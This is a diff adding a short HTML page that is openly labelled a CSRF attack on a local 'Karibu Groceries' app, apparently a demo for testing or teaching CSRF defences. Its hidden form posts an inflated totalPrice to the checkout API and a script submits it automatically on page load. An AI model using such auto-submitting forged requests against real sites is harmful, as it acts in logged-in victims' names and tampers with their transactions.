@@ -1,0 +1,21 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Malicious CSRF Attack</title>
+  </head>
+  <body>
+    <h3>Malicious Page</h3>
+    <p>If you are logged in to Karibu Groceries, this page will try to submit a fake checkout request.</p>
+
+    <!-- Hidden malicious form -->
+    <form id="attackForm" action="http://localhost:3000/api/checkout" method="POST">
+      <!-- Attacker changes the price -->
+      <input type="hidden" name="totalPrice" value="999999" />
+    </form>
+
+    <script>
+      // Automatically submit the form when the victim visits this page
+      document.getElementById("attackForm").submit();
+    </script>
+  </body>
+</html>
